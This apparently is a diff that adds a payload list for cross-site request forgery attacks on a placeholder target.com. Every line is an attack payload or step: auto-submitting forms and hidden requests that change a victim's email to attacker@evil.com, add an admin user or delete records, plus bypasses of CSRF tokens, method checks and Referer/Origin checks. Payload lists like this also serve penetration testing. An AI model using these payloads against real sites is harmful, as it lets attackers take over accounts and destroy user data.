@@ -1,0 +1,49 @@
+<form action="https://target.com/account/email" method="POST"><input type="email" name="email" value="attacker@evil.com"><input type="submit" value="Submit"></form>
+<form action="https://target.com/account/email" method="POST"><input type="email" name="email" value="attacker@evil.com"></form><script>document.forms[0].submit()</script>
+<form action="https://target.com/admin/add" method="POST"><input type="hidden" name="username" value="attacker"></form><script>document.forms[0].submit()</script>
+<body onload="document.forms[0].submit()"><form action="https://target.com/api/user" method="POST"><input name="email" value="attacker@evil.com"></form></body>
+<iframe name="csrf" style="display:none"></iframe><form target="csrf" action="https://target.com/account" method="POST"><input name="email" value="attacker@evil.com"></form><script>document.forms[0].submit()</script>
+<img src="https://target.com/account/delete?id=123" style="display:none">
+<img src="https://target.com/api/v1/users/123/delete">
+<script>fetch('https://target.com/api/user',{method:'POST',credentials:'include',headers:{'Content-Type':'application/x-www-form-urlencoded'},body:'email=attacker@evil.com'})</script>
+<script>fetch('https://target.com/api/user',{method:'POST',mode:'no-cors',credentials:'include',body:'email=attacker@evil.com'})</script>
+<script>fetch('https://target.com/api/user',{method:'PUT',credentials:'include',headers:{'Content-Type':'application/json'},body:JSON.stringify({email:'attacker@evil.com'})})</script>
+<script>var x=new XMLHttpRequest();x.open('POST','https://target.com/api/user',true);x.withCredentials=true;x.setRequestHeader('Content-Type','application/x-www-form-urlencoded');x.send('email=attacker@evil.com')</script>
+<form action="https://target.com/api/user" method="POST" enctype="text/plain"><input name='{"email":"attacker@evil.com","x":"' value='"}'></form><script>document.forms[0].submit()</script>
+<form action="https://target.com/api/user" method="POST" enctype="text/plain"><input name='{"email":"attacker@evil.com"}' value=''></form><script>document.forms[0].submit()</script>
+<form action="https://target.com/api/user?_method=PUT" method="POST"><input name="email" value="attacker@evil.com"></form><script>document.forms[0].submit()</script>
+<form action="https://target.com/api/user" method="POST"><input name="_method" value="PUT"><input name="email" value="attacker@evil.com"></form><script>document.forms[0].submit()</script>
+<form action="https://target.com/api/user" method="POST"><input name="_method" value="DELETE"><input name="id" value="123"></form><script>document.forms[0].submit()</script>
+<form action="https://target.com/api/user" method="POST"><input name="httpMethod" value="DELETE"><input name="id" value="123"></form><script>document.forms[0].submit()</script>
+<iframe sandbox srcdoc="<form action='https://target.com/api/user' method='POST'><input name='email' value='attacker@evil.com'></form><script>document.forms[0].submit()</script>"></iframe>
+<iframe src="data:text/html,<form action='https://target.com/api/user' method='POST'><input name='email' value='attacker@evil.com'></form><script>document.forms[0].submit()</script>"></iframe>
+<iframe src="data:text/html;base64,PGZvcm0gYWN0aW9uPSdodHRwczovL3RhcmdldC5jb20vYXBpL3VzZXInIG1ldGhvZD0nUE9TVCc+PGlucHV0IG5hbWU9J2VtYWlsJyB2YWx1ZT0nYXR0YWNrZXJAZXZpbC5jb20nPjwvZm9ybT48c2NyaXB0PmRvY3VtZW50LmZvcm1zWzBdLnN1Ym1pdCgpPC9zY3JpcHQ+"></iframe>
+<meta name="referrer" content="no-referrer"><form action="https://target.com/api/user" method="POST"><input name="email" value="attacker@evil.com"></form><script>document.forms[0].submit()</script>
+<form action="https://target.com/api/user" method="POST"><input name="email" value="attacker@evil.com"><input name="csrf_token" value=""></form><script>document.forms[0].submit()</script>
+<form action="https://target.com/api/user" method="POST"><input name="email" value="attacker@evil.com"><input name="csrf_token" value="attacker"></form><script>document.forms[0].submit()</script>
+<form action="https://target.com/api/user" method="POST"><input name="email" value="attacker@evil.com"><input name="_token" value=""></form><script>document.forms[0].submit()</script>
+<form action="https://target.com/api/user" method="POST"><input name="email" value="attacker@evil.com"><input name="authenticity_token" value=""></form><script>document.forms[0].submit()</script>
+Remove CSRF token parameter from request
+Remove Referer header from request
+Remove Origin header from request
+Send request with Origin: null
+Send request with Referer: https://evil.com/
+Change POST to GET on state-changing endpoint
+Add X-HTTP-Method-Override: POST on GET endpoint
+Send token in GET query while endpoint validates body
+Send token in body while endpoint validates query
+Send empty token value
+Send attacker-controlled token value
+Send duplicate token parameters with one valid-looking value
+Use another user's valid CSRF token
+Use token from different session
+Use token from different subdomain
+Reuse token after logout/login
+Exploit missing token validation on JSON endpoint
+Exploit missing token validation on multipart/form-data endpoint
+Bypass token check via method override
+Bypass Referer check with https://target.com.evil.com/
+Bypass Referer check with https://evil.com/?target.com
+Bypass Origin check with null origin via sandboxed iframe
+GET /api/user/email?email=attacker@evil.com
+POST /api/user/email HTTP/1.1\\nHost: target.com\\nContent-Type: application/x-www-form-urlencoded\\n\\nemail=attacker@evil.com
